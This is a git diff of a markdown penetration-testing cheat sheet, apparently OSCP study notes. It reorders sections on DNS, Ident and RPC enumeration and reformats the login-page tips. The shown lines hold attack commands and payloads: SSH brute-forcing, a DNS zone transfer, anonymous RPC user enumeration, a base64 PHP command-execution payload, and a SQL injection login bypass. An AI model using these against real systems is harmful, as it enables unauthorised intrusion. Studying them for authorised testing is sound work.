@@ -62,6 +62,29 @@ nmap -p 22 --script ssh-brute.nse <target> -vvv
 ```
 
 
+
+### 53/tcp (DNS)
+`dig axfr @<DNS_IP>`
+
+
+### 113/tcp (Ident)
+`ident-user-enum 192.168.202.60 22 53 113 5432 8080 10000 (---> use ports those are openning on the target host)`
+
+![image](https://github.com/user-attachments/assets/0db75d06-cde8-40e3-8b73-2d583b049f44)
+https://github.com/WDavid404/PG-Box/issues/63
+
+
+### 135/tcp(rpcclient), 3389/tcp (xfeerdp), 5985/tcp(evil-winrm), 5901/tcp(vncview)
+https://github.com/WDavid404/OSCP/issues/5#issuecomment-1775021405
+```
+Try anonymous access RPC service and enum user
+rpcclient -U '' -N 192.168.241.175
+
+then, 
+input "enumdomusers" command
+```
+
+
 ### 139/tcp, 445/tcp (SMB)
 ```
 enum4linux -a target_ip
@@ -88,28 +111,6 @@ If we succcessfuly login to SMB or FTP
 google for exploit
 - e.g. How to exploit port 6667
 
-
-
-### 53/tcp (DNS)
-`dig axfr @<DNS_IP>`
-
-
-### 113/tcp (Ident)
-`ident-user-enum 192.168.202.60 22 53 113 5432 8080 10000 (---> use ports those are openning on the target host)`
-
-![image](https://github.com/user-attachments/assets/0db75d06-cde8-40e3-8b73-2d583b049f44)
-https://github.com/WDavid404/PG-Box/issues/63
-
-
-### 135/tcp(rpcclient), 3389/tcp (xfeerdp), 5985/tcp(evil-winrm), 5901/tcp(vncview)
-https://github.com/WDavid404/OSCP/issues/5#issuecomment-1775021405
-```
-Try anonymous access RPC service and enum user
-rpcclient -U '' -N 192.168.241.175
-
-then, 
-input "enumdomusers" command
-```
 
 ### 873/tcp (Rsync)
 https://github.com/WDavid404/PG-Box/issues/48#issuecomment-2290436865
@@ -206,10 +207,10 @@ data://text/plain;base64,PD9waHAgZWNobyBzeXN0ZW0oJF9HRVRbImNtZCJdKTs/Pg==&cmd=ls
 ```
 
 ### 当遇到login画面，我们有三个思路
-1，尝试default credential
+#### 1，尝试default credential
 https://github.com/WDavid404/OSCP/issues/5#issuecomment-2599371086
 
-2. 尝试bypass方法 or SQL injection
+#### 2. 尝试bypass方法 or SQL injection
 https://github.com/WDavid404/OSCP/issues/5#issuecomment-2600825055
 ```
 <username>' OR 1=1 #
@@ -223,7 +224,7 @@ https://github.com/WDavid404/OSCP/issues/5#issuecomment-2600825055
 
 ```
 
-3. 生成wordlist进行bruteforce
+#### 3. 生成wordlist进行bruteforce
 Note：生成的wordlist也可以同时作为username list和password list使用。
 https://github.com/WDavid404/OSCP/issues/5#issuecomment-1914520712
 ```
